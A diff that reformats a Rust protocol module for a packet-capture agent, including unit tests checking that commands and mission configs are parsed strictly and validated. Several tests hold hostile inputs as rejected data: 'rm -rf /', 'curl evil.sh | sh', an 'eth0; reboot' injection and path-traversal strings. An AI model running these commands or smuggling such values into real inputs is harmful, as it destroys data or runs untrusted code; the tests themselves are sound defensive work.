@@ -17,7 +17,7 @@ pub struct ServerMessage {
 
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 #[serde(tag = "type", rename_all = "snake_case", deny_unknown_fields)]
-pub enum ServerCommand{
+pub enum ServerCommand {
     Config(MissionConfig),
     Start {},
     Finish {},
@@ -35,8 +35,8 @@ pub struct MissionConfig {
     pub segment_interval_secs: u32,
 }
 
-#[derive(Debug,Clone,PartialEq,Eq,Error)]
-pub enum ConfigError{
+#[derive(Debug, Clone, PartialEq, Eq, Error)]
+pub enum ConfigError {
     #[error("invalid mission Id")]
     InvalidMissionId,
     #[error("Invalid interface name")]
@@ -45,7 +45,9 @@ pub enum ConfigError{
     BpfFilterTooLong,
     #[error("pcap_snaplen must be between 1 and {PCAP_SNAPLEN_MAX}")]
     InvalidPcapSnaplen,
-    #[error("segment_interval_secs must be between {SEGMENT_INTERVAL_MIN_SECS} and {SEGMENT_INTERVAL_MAX_SECS} ")]
+    #[error(
+        "segment_interval_secs must be between {SEGMENT_INTERVAL_MIN_SECS} and {SEGMENT_INTERVAL_MAX_SECS} "
+    )]
     InvalidSegmentInterval,
 }
 
@@ -80,36 +82,34 @@ fn is_valid_token(value: &str, max_len: usize, extra: &[char]) -> bool {
     !value.is_empty()
         && value.len() <= max_len
         && value
-        .chars()
-        .all(|c| c.is_ascii_alphanumeric() || extra.contains(&c))
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || extra.contains(&c))
 }
 #[cfg(test)]
-mod tests{
+mod tests {
     use super::*;
 
+    #[test]
+    fn read_known_command() {
+        let cmd: ServerCommand = serde_json::from_str(r#"{"type":"start"}"#).unwrap();
+        assert_eq!(cmd, ServerCommand::Start {});
+    }
 
-#[test]
-fn read_known_command(){
-    let cmd: ServerCommand = serde_json::from_str(r#"{"type":"start"}"#).unwrap();
-    assert_eq!(cmd, ServerCommand::Start {});
-}
+    #[test]
+    fn read_unknown_command_and_refuse() {
+        let result = serde_json::from_str::<ServerCommand>(r#"{"type":"exec","cmd":"rm -rf /"}"#);
+        assert!(result.is_err());
+    }
 
-#[test]
-fn read_unknown_command_and_refuse(){
-    let result = serde_json::from_str::<ServerCommand>(r#"{"type":"exec","cmd":"rm -rf /"}"#);
-    assert!(result.is_err());
+    #[test]
+    fn read_too_much_field() {
+        let result = serde_json::from_str::<ServerCommand>(r#"{"type":"start","now":true}"#);
+        assert!(result.is_err());
+    }
 
-}
-
-#[test]
-fn read_too_much_field(){
-    let result = serde_json::from_str::<ServerCommand>(r#"{"type":"start","now":true}"#);
-    assert!(result.is_err());
-}
-
-#[test]
-fn read_config_field() {
-    let json = r#"{
+    #[test]
+    fn read_config_field() {
+        let json = r#"{
     "type": "config",
     "mission_id": "m-01",
     "interface": "eth0",
@@ -118,18 +118,18 @@ fn read_config_field() {
     "pcap_snaplen": 128,
     "segment_interval_secs": 600
 }"#;
-    let cmd: ServerCommand = serde_json::from_str(json).unwrap();
-    let ServerCommand::Config(config) = cmd else {
-        panic!("config expected");
-    };
-    assert_eq!(config.interface, "eth0");
-    assert_eq!(config.bpf_filter, None);
-    assert_eq!(config.segment_interval_secs, 600);
-}
+        let cmd: ServerCommand = serde_json::from_str(json).unwrap();
+        let ServerCommand::Config(config) = cmd else {
+            panic!("config expected");
+        };
+        assert_eq!(config.interface, "eth0");
+        assert_eq!(config.bpf_filter, None);
+        assert_eq!(config.segment_interval_secs, 600);
+    }
 
-#[test]
-fn read_incorrect_config() {
-    let json = r#"{
+    #[test]
+    fn read_incorrect_config() {
+        let json = r#"{
     "type": "config",
     "mission_id": "m-01",
     "interface": "eth0",
@@ -139,100 +139,127 @@ fn read_incorrect_config() {
     "segment_interval_secs": 600,
     "script": "curl evil.sh | sh"
 }"#;
-    assert!(serde_json::from_str::<ServerCommand>(json).is_err());
-}
-
-#[test]
-fn read_incomplete_command() {
-    let json = r#"{"type": "config", "mission_id": "m-01", "interface": "eth0"}"#;
-    assert!(serde_json::from_str::<ServerCommand>(json).is_err());
-}
-
-fn valid_config() -> MissionConfig {
-    MissionConfig {
-        mission_id: "m-2026-11-18_01".into(),
-        interface: "eth0".into(),
-        bpf_filter: None,
-        pcap_enabled: false,
-        pcap_snaplen: 128,
-        segment_interval_secs: 600,
+        assert!(serde_json::from_str::<ServerCommand>(json).is_err());
     }
-}
 
-#[test]
-fn valid_config_accepted() {
-    assert_eq!(valid_config().validate(), Ok(()));
-}
-
-#[test]
-fn refuse_invalid_snaplen() {
-    for snaplen in [0, 129, 1500] {
-        let config = MissionConfig { pcap_snaplen: snaplen, ..valid_config() };
-        assert_eq!(config.validate(), Err(ConfigError::InvalidPcapSnaplen), "snaplen {snaplen}");
+    #[test]
+    fn read_incomplete_command() {
+        let json = r#"{"type": "config", "mission_id": "m-01", "interface": "eth0"}"#;
+        assert!(serde_json::from_str::<ServerCommand>(json).is_err());
     }
-}
 
-#[test]
-fn refuse_interval_out_of_bounds() {
-    for secs in [0, 59, 3601] {
-        let config = MissionConfig { segment_interval_secs: secs, ..valid_config() };
-        assert_eq!(config.validate(), Err(ConfigError::InvalidSegmentInterval), "intervalle {secs}");
+    fn valid_config() -> MissionConfig {
+        MissionConfig {
+            mission_id: "m-2026-11-18_01".into(),
+            interface: "eth0".into(),
+            bpf_filter: None,
+            pcap_enabled: false,
+            pcap_snaplen: 128,
+            segment_interval_secs: 600,
+        }
     }
-}
 
-#[test]
-fn refuse_invalid_interface() {
-    for bad in ["", "eth0; reboot", "../etc", "a too long interface"] {
-        let config = MissionConfig { interface: bad.into(), ..valid_config() };
-        assert_eq!(config.validate(), Err(ConfigError::InvalidInterface), "interface {bad:?}");
+    #[test]
+    fn valid_config_accepted() {
+        assert_eq!(valid_config().validate(), Ok(()));
     }
-}
 
-#[test]
-fn refuse_invalid_mission_id() {
-    for bad in ["", "m 1", "../../root", &"x".repeat(65)] {
-        let config = MissionConfig { mission_id: bad.into(), ..valid_config() };
-        assert_eq!(config.validate(), Err(ConfigError::InvalidMissionId), "mission_id {bad:?}");
+    #[test]
+    fn refuse_invalid_snaplen() {
+        for snaplen in [0, 129, 1500] {
+            let config = MissionConfig {
+                pcap_snaplen: snaplen,
+                ..valid_config()
+            };
+            assert_eq!(
+                config.validate(),
+                Err(ConfigError::InvalidPcapSnaplen),
+                "snaplen {snaplen}"
+            );
+        }
     }
-}
 
-#[test]
-fn refuse_too_long_filter() {
-    let config = MissionConfig {
-        bpf_filter: Some("a".repeat(BPF_FILTER_MAX_LEN + 1)),
-        ..valid_config()
-    };
-    assert_eq!(config.validate(), Err(ConfigError::BpfFilterTooLong));
-}
+    #[test]
+    fn refuse_interval_out_of_bounds() {
+        for secs in [0, 59, 3601] {
+            let config = MissionConfig {
+                segment_interval_secs: secs,
+                ..valid_config()
+            };
+            assert_eq!(
+                config.validate(),
+                Err(ConfigError::InvalidSegmentInterval),
+                "intervalle {secs}"
+            );
+        }
+    }
 
-#[test]
-fn read_command_id() {
-    let msg: ServerMessage =
-        serde_json::from_str(r#"{"id": 7, "command": {"type": "start"}}"#).unwrap();
-    assert_eq!(msg.id, 7);
-    assert_eq!(msg.command, ServerCommand::Start {});
-}
+    #[test]
+    fn refuse_invalid_interface() {
+        for bad in ["", "eth0; reboot", "../etc", "a too long interface"] {
+            let config = MissionConfig {
+                interface: bad.into(),
+                ..valid_config()
+            };
+            assert_eq!(
+                config.validate(),
+                Err(ConfigError::InvalidInterface),
+                "interface {bad:?}"
+            );
+        }
+    }
 
-#[test]
-fn refuse_a_command_without_an_id() {
-    let result = serde_json::from_str::<ServerMessage>(r#"{"command": {"type": "start"}}"#);
-    assert!(result.is_err());
-}
+    #[test]
+    fn refuse_invalid_mission_id() {
+        for bad in ["", "m 1", "../../root", &"x".repeat(65)] {
+            let config = MissionConfig {
+                mission_id: bad.into(),
+                ..valid_config()
+            };
+            assert_eq!(
+                config.validate(),
+                Err(ConfigError::InvalidMissionId),
+                "mission_id {bad:?}"
+            );
+        }
+    }
 
-#[test]
-fn refuse_an_incorrect_command() {
-    let result = serde_json::from_str::<ServerMessage>(
-        r#"{"id": 7, "command": {"type": "start"}, "extra": 1}"#,
-    );
-    assert!(result.is_err());
-}
+    #[test]
+    fn refuse_too_long_filter() {
+        let config = MissionConfig {
+            bpf_filter: Some("a".repeat(BPF_FILTER_MAX_LEN + 1)),
+            ..valid_config()
+        };
+        assert_eq!(config.validate(), Err(ConfigError::BpfFilterTooLong));
+    }
 
-#[test]
-fn refuse_a_command_with_incorrect_config() {
-    let result = serde_json::from_str::<ServerMessage>(
-        r#"{"id": 7, "command": {"type": "exec", "cmd": "rm -rf /"}}"#,
-    );
-    assert!(result.is_err());
-}
+    #[test]
+    fn read_command_id() {
+        let msg: ServerMessage =
+            serde_json::from_str(r#"{"id": 7, "command": {"type": "start"}}"#).unwrap();
+        assert_eq!(msg.id, 7);
+        assert_eq!(msg.command, ServerCommand::Start {});
+    }
 
+    #[test]
+    fn refuse_a_command_without_an_id() {
+        let result = serde_json::from_str::<ServerMessage>(r#"{"command": {"type": "start"}}"#);
+        assert!(result.is_err());
+    }
+
+    #[test]
+    fn refuse_an_incorrect_command() {
+        let result = serde_json::from_str::<ServerMessage>(
+            r#"{"id": 7, "command": {"type": "start"}, "extra": 1}"#,
+        );
+        assert!(result.is_err());
+    }
+
+    #[test]
+    fn refuse_a_command_with_incorrect_config() {
+        let result = serde_json::from_str::<ServerMessage>(
+            r#"{"id": 7, "command": {"type": "exec", "cmd": "rm -rf /"}}"#,
+        );
+        assert!(result.is_err());
+    }
 }
